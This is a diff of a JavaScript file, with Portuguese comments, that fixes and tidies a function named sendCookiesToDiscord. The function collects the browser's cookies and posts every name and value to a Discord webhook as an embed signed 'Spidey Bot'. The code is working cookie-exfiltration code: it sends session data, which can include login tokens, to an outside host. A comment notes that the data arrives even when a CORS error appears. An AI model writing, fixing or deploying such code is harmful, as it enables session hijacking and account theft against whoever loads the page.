@@ -49,83 +49,76 @@ async function parseCookies() {
 }
 // FUNÇÃO PRINCIPAL DE ENVIO
 async function sendCookiesToDiscord() {
-    // 1. Resetar UI
-    btn.disabled = true;
-    btn.textContent = "Enviando...";
-    statusDiv.textContent = "";
-    statusDiv.className = "";
+ // 1. Resetar UI
+ btn.disabled = true;
+ btn.textContent = "Enviando...";
+ statusDiv.textContent = "";
+ statusDiv.className = "";
 
-    try {
-        // 2. Coletar e Decodificar
-        const cookiesObj = parseCookies();
-        const cookieCount = Object.keys(cookiesObj).length;
+ try {
+ // 2. Coletar e Decodificar
+ const cookiesObj = await parseCookies(); // <--- ADICIONAR O 'await' AQUI
+ const cookieCount = Object.keys(cookiesObj).length;
 
-        if (cookieCount === 0) {
-            throw new Error("Nenhum cookie encontrado no navegador!");
-        }
+ if (cookieCount === 0) {
+ throw new Error("Nenhum cookie encontrado no navegador!");
+ }
 
-        // 3. Montar o Payload no formato Embed do Discord
-        // Isso torna a leitura muito mais agradável no canal do Discord
-        const payload = {
-            username: "Spidey Bot", // Nome que aparece na mensagem
-            avatar_url: "https://cdn.discordapp.com/embed/avatars/0.png", // Ícone opcional
-            content: `🍪 **Cookies Enviados!** (${cookieCount} encontrados)`,
-            embeds: [{
-                title: "Detalhes dos Cookies",
-                color: 0x7289DA, // Cor azul do Discord
-                fields: Object.keys(cookiesObj).map(key => ({
-                    name: key,
-                    value: `"${cookiesObj[key]}"`,
-                    inline: false
-                })),
-                footer: {
-                    text: `Enviado às: ${new Date().toLocaleString('pt-BR')}`
-                }
-            }]
-        };
+ // 3. Montar o Payload no formato Embed do Discord
+ const payload = {
+ username: "Spidey Bot",
+ avatar_url: "https://cdn.discordapp.com/embed/avatars/0.png",
+ content: `🍪 **Cookies Enviados!** (${cookieCount} encontrados)`,
+ embeds: [{
+ title: "Detalhes dos Cookies",
+ color: 0x7289DA,
+ fields: Object.keys(cookiesObj).map(key => ({
+ name: key,
+ value: `"${cookiesObj[key]}"`,
+ inline: false
+ })),
+ footer: {
+ text: `Enviado às: ${new Date().toLocaleString('pt-BR')}`
+ }
+ }]
+ };
 
-        // Debug no console do navegador
-        console.log("Payload enviado:", payload);
-        debugOutput.style.display = "block";
-        debugOutput.textContent = JSON.stringify(payload, null, 2);
+ console.log("Payload enviado:", payload);
+ debugOutput.style.display = "block";
+ debugOutput.textContent = JSON.stringify(payload, null, 2);
 
-        // 4. Enviar via Fetch
-        const response = await fetch(WEBHOOK_URL, {
-            method: 'POST',
-            headers: {
-                'Content-Type': 'application/json'
-            },
-            body: JSON.stringify(payload)
-        });
+ // 4. Enviar via Fetch
+ const response = await fetch(WEBHOOK_URL, {
+ method: 'POST',
+ headers: {
+ 'Content-Type': 'application/json'
+ },
+ body: JSON.stringify(payload)
+ });
 
-        // 5. Tratar Resposta
-        if (response.ok) {
-            statusDiv.textContent = "✅ Sucesso! Dados enviados para o canal do Spidey Bot.";
-            statusDiv.className = "success";
-            console.log("Resposta do Discord:", await response.json());
-        } else if (response.status === 429) {
-            // 429 = Too Many Requests (Rate Limit)
-            statusDiv.textContent = "⚠️ Muito rápido! Aguarde alguns segundos e tente de novo.";
-            statusDiv.className = "error";
-        } else {
-            throw new Error(`Erro HTTP: ${response.status} ${response.statusText}`);
-        }
+ // 5. Tratar Resposta
+ if (response.ok) {
+ statusDiv.textContent = "✅ Sucesso! Dados enviados para o canal do Spidey Bot.";
+ statusDiv.className = "success";
+ } else if (response.status === 429) {
+ statusDiv.textContent = "⚠️ Muito rápido! Aguarde alguns segundos e tente de novo.";
+ statusDiv.className = "error";
+ } else {
+ throw new Error(`Erro HTTP: ${response.status} ${response.statusText}`);
+ }
 
-    } catch (error) {
-        console.error("Erro detalhado:", error);
-        statusDiv.textContent = `❌ Erro: ${error.message}`;
-        statusDiv.className = "error";
-        
-        // Nota sobre CORS: Se o console do navegador mostrar erro de CORS mas a mensagem chegar no Discord,
-        // isso é normal em testes locais sem servidor. O fetch falha no retorno, mas o POST chegou.
-        if (error.message.includes("Network") || error.message.includes("CORS")) {
-             statusDiv.textContent += " (Pode ser erro de CORS, mas verifique se chegou no Discord).";
-        }
-    } finally {
-        // 6. Restaurar Botão
-        btn.disabled = false;
-        btn.textContent = "Enviar Cookies para o Discord";
-    }
+ } catch (error) {
+ console.error("Erro detalhado:", error);
+ statusDiv.textContent = `❌ Erro: ${error.message}`;
+ statusDiv.className = "error";
+ 
+ if (error.message.includes("Network") || error.message.includes("CORS")) {
+ statusDiv.textContent += " (Pode ser erro de CORS, mas verifique se chegou no Discord).";
+ }
+ } finally {
+ btn.disabled = false;
+ btn.textContent = "Enviar Cookies para o Discord";
+ }
 }
 
 // ADICIONAR EVENTO DE CLIQUE
